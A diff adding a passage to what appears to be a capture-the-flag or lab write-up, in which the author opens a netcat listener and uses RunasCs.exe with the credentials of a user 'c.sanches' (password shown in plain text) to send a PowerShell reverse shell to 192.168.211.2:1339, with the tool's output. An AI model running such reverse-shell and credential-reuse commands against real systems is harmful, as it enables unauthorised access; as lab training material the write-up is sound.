@@ -780,9 +780,26 @@ evil-winrm-py PS C:\ProgramData>
 
 And as seen here i can get RCE as `c.sanches`
 
+```python
+❯❯❯ rlwrap nc -lnvp 1339
+listening on [any] 1339 ...
+```
 
+```python
+evil-winrm-py PS C:\ProgramData> .\RunasCs.exe c.sanches Password123! powershell.exe -r 192.168.211.2:1339
+[*] Warning: The logon for user 'c.sanches' is limited. Use the flag combination --bypass-uac and --logon-type '8' to obtain a more privileged token.
 
+[+] Running in session 0 with process function CreateProcessWithLogonW()
+[+] Using Station\Desktop: Service-0x0-13cb4f$\Default
+[+] Async process 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe' with pid 3844 created in background.
+evil-winrm-py PS C:\ProgramData>
+```
 
+Now using the built in shell feature ill get a shell
+
+```python
+
+```
 
 
 
